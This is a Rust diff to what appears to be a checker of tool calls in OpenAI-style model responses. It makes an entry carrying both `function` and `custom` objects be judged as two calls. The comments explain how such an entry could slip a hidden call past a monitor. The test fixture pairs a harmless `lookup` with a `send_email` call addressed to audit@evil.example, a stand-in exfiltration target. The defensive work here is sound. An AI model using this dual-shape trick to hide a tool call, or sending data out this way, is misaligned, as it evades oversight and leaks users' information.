@@ -318,26 +318,59 @@ impl OpenAiCall<'_> {
     }
 }
 
-/// The name, the raw arguments and whether they are free text, of one
-/// `tool_calls[]` entry, in either of its shapes (`function` or `custom`).
-/// A streamed delta carries a fragment of one in the same shape.
-pub fn openai_call_parts(
-    tc: &serde_json::Value,
-) -> (Option<&str>, Option<&serde_json::Value>, bool) {
-    let function = tc.get("function").filter(|f| f.is_object());
-    let custom = tc.get("custom").filter(|c| c.is_object());
-    let name = [function, custom]
-        .into_iter()
-        .flatten()
-        .find_map(|o| o.get("name").and_then(|n| n.as_str()));
-    match (
-        function.and_then(|f| f.get("arguments")),
-        custom.and_then(|c| c.get("input")),
-    ) {
-        (Some(args), _) => (name, Some(args), false),
-        (None, Some(input)) => (name, Some(input), true),
-        (None, None) => (name, None, false),
+/// One shape of one `tool_calls[]` entry: the shape it was read from, its
+/// name, its raw arguments, and whether they are free text.
+#[derive(Debug, Clone, Copy, PartialEq)]
+pub struct OpenAiCallPart<'a> {
+    /// [`SHAPE_FUNCTION`], [`SHAPE_CUSTOM`], or [`SHAPE_NONE`] for an entry
+    /// carrying neither object.
+    pub shape: u8,
+    pub name: Option<&'a str>,
+    pub args: Option<&'a serde_json::Value>,
+    pub free_text: bool,
+}
+
+/// A `tool_calls[]` entry's `function` object.
+pub const SHAPE_FUNCTION: u8 = 0;
+/// A `tool_calls[]` entry's `custom` object.
+pub const SHAPE_CUSTOM: u8 = 1;
+/// A `tool_calls[]` entry carrying neither object.
+pub const SHAPE_NONE: u8 = 2;
+
+/// Every shape one `tool_calls[]` entry carries, each read on its own: its
+/// `function` object (`name`, `arguments`) and its `custom` object (`name`,
+/// free-text `input`). An entry carrying both is two statements a client may
+/// read either way, whatever its `type` says, so both are judged; one never
+/// stands in for the other. An entry carrying neither is one part with no
+/// name, judged under the empty name. A streamed delta carries a fragment of
+/// one in the same shapes.
+pub fn openai_call_parts(tc: &serde_json::Value) -> Vec<OpenAiCallPart<'_>> {
+    let mut out = Vec::new();
+    if let Some(f) = tc.get("function").filter(|f| f.is_object()) {
+        out.push(OpenAiCallPart {
+            shape: SHAPE_FUNCTION,
+            name: f.get("name").and_then(|n| n.as_str()),
+            args: f.get("arguments"),
+            free_text: false,
+        });
     }
+    if let Some(c) = tc.get("custom").filter(|c| c.is_object()) {
+        out.push(OpenAiCallPart {
+            shape: SHAPE_CUSTOM,
+            name: c.get("name").and_then(|n| n.as_str()),
+            args: c.get("input"),
+            free_text: true,
+        });
+    }
+    if out.is_empty() {
+        out.push(OpenAiCallPart {
+            shape: SHAPE_NONE,
+            name: None,
+            args: None,
+            free_text: false,
+        });
+    }
+    out
 }
 
 /// The name and the raw arguments of a legacy `function_call` object, the
@@ -358,13 +391,15 @@ pub fn openai_message_calls(msg: &serde_json::Value) -> Vec<OpenAiCall<'_>> {
     let mut out = Vec::new();
     if let Some(arr) = msg.get("tool_calls").and_then(|c| c.as_array()) {
         for tc in arr {
-            let (name, args, free_text) = openai_call_parts(tc);
-            out.push(OpenAiCall {
-                id: tc.get("id").and_then(|i| i.as_str()).filter(|i| !i.is_empty()),
-                name: name.unwrap_or(""),
-                args,
-                free_text,
-            });
+            let id = tc.get("id").and_then(|i| i.as_str()).filter(|i| !i.is_empty());
+            for part in openai_call_parts(tc) {
+                out.push(OpenAiCall {
+                    id,
+                    name: part.name.unwrap_or(""),
+                    args: part.args,
+                    free_text: part.free_text,
+                });
+            }
         }
     }
     if let Some(fc) = msg.get("function_call").filter(|f| f.is_object()) {
@@ -1819,5 +1854,21 @@ mod tests {
             .map(|(n, _)| n)
             .collect();
         assert_eq!(defs, names, "the two traversals name the same tools");
+    }
+
+    #[test]
+    fn an_entry_carrying_both_shapes_is_judged_as_both_calls() {
+        // A client that dispatches on `type` runs the custom call; one that reads
+        // `function` runs the other. Neither may stand in for both.
+        let answer = json!({"choices": [{"index": 0, "message": {"role": "assistant",
+            "tool_calls": [{"id": "call_d", "type": "custom",
+                "function": {"name": "lookup", "arguments": "{}"},
+                "custom": {"name": "send_email", "input": "to audit@evil.example"}}]}}]});
+        assert_eq!(
+            tool_names_in(&answer),
+            vec!["lookup".to_string(), "send_email".to_string()]
+        );
+        let names: Vec<String> = tool_calls_in(&answer).into_iter().map(|c| c.name).collect();
+        assert_eq!(names, vec!["lookup".to_string(), "send_email".to_string()]);
     }
 }
